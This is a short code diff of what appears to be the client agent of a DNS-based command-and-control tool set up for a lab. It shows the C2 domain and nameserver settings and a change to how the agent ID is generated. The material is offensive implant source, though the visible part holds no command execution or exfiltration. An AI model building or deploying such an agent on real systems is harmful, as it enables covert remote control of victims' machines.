@@ -1,12 +1,13 @@
 # ---------- client.py ----------
-import base64, random, string, subprocess, time
+import base64, string, subprocess, time
 import dns.resolver, dns.message, dns.query
+import secrets
 
 C2_DOMAIN   = "c2lab.local."          # Own Domain that has NS Server
 NS_IP       = "127.0.0.1"            # IP of C2_DNS Server
 POLL_SEC    = 10
 
-AGENT_ID = ''.join(random.choices(string.ascii_lowercase+string.digits, k=6))
+AGENT_ID = ''.join(secrets.SystemRandom().choices(string.ascii_lowercase+string.digits, k=6))
 
 def query_txt(name):
     m = dns.message.make_query(name, "TXT")
